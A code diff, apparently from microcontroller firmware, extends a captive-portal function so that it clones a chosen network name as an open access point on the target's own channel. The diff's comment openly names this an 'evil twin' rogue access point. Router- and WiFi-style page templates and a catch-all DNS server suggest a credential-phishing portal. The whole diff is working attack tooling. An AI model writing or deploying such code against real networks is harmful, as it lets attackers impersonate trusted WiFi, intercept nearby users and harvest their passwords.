@@ -44,15 +44,18 @@ void portalInit() {
   }
 }
 
-bool portalStart(const String& ssid, const String& tmpl) {
+bool portalStart(const String& ssid, const String& tmpl, uint8_t channel) {
   if (ssid.length() == 0 || ssid.length() > 32) return false;
   s_page = (tmpl == "wifi") ? PORTAL_WIFI : PORTAL_ROUTER;
   s_clonedSsid = ssid;
 
-  // Reconfigure the AP as an OPEN network with the chosen (cloned) SSID.
+  // Reconfigure the AP as an OPEN network with the chosen (cloned) SSID. A
+  // channel is given when cloning a specific AP (evil twin), so the rogue AP
+  // sits on the target's channel; 0 keeps the default.
   WiFi.softAPdisconnect(false);
   WiFi.softAPConfig(s_ip, s_ip, IPAddress(255, 255, 255, 0));
-  WiFi.softAP(ssid.c_str());                 // open, no password
+  if (channel) WiFi.softAP(ssid.c_str(), nullptr, channel);  // open, on target channel
+  else         WiFi.softAP(ssid.c_str());                     // open, default channel
   delay(100);
 
   s_dns.setErrorReplyCode(DNSReplyCode::NoError);
